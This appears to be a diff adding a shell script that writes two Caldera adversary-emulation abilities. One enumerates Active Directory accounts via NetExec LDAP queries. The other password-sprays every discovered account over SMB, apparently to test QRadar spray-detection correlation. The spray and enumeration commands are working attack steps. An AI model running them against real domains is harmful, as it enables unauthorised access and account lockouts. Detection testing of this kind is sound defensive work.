@@ -1,0 +1,46 @@
+BASE_DIR="plugins/stockpile/data"
+[ ! -d "$BASE_DIR" ] && BASE_DIR="data"
+
+cat << 'EOF' > "$BASE_DIR/abilities/discovery/1b8a0001-0001-4000-8000-000000000001.yml"
+- id: 1b8a0001-0001-4000-8000-000000000001
+  name: NXC Domain and Account Enumeration
+  description: Executes LDAP queries via NetExec to enumerate all domain accounts and stores them for downstream spray attacks.
+  tactic: discovery
+  technique:
+    attack_id: T1087.002
+    name: "Account Discovery: Domain Account"
+  platforms:
+    linux:
+      sh:
+        command: |
+          nxc ldap #{target.dc.ip} -u #{domain.user} -p '#{domain.password}' -d #{domain.name} --users | awk '{print $5}' | grep -E '^[a-zA-Z0-9._-]+$' | sort -u > /tmp/discovered_domain_users.txt
+          echo "[+] Total accounts discovered: $(wc -l < /tmp/discovered_domain_users.txt)"
+        cleanup: ""
+        timeout: 120
+EOF
+
+cat << 'EOF' > "$BASE_DIR/abilities/initial-access/1b8a0001-0001-4000-8000-000000000005.yml"
+- id: 1b8a0001-0001-4000-8000-000000000005
+  name: NXC Horizontal Password Spraying
+  description: Performs a horizontal password spray against all accounts discovered in Phase 1 to validate QRadar Event 4625 spray correlation.
+  tactic: initial-access
+  technique:
+    attack_id: T1110.003
+    name: "Brute Force: Password Spraying"
+  platforms:
+    linux:
+      sh:
+        command: |
+          if [ ! -s /tmp/discovered_domain_users.txt ]; then
+            echo "[!] Discovery list not found, extracting domain users dynamically..."
+            nxc ldap #{target.dc.ip} -u #{domain.user} -p '#{domain.password}' -d #{domain.name} --users | awk '{print $5}' | grep -E '^[a-zA-Z0-9._-]+$' | sort -u > /tmp/discovered_domain_users.txt
+          fi
+          
+          echo "[*] Spraying single test password across $(wc -l < /tmp/discovered_domain_users.txt) accounts..."
+          nxc smb #{target.dc.ip} -u /tmp/discovered_domain_users.txt -p '#{spray.password}' -d #{domain.name} --continue-on-success
+        cleanup: |
+          rm -f /tmp/discovered_domain_users.txt
+        timeout: 300
+EOF
+
+echo "[+] Successfully updated Ability 1 and Ability 5."
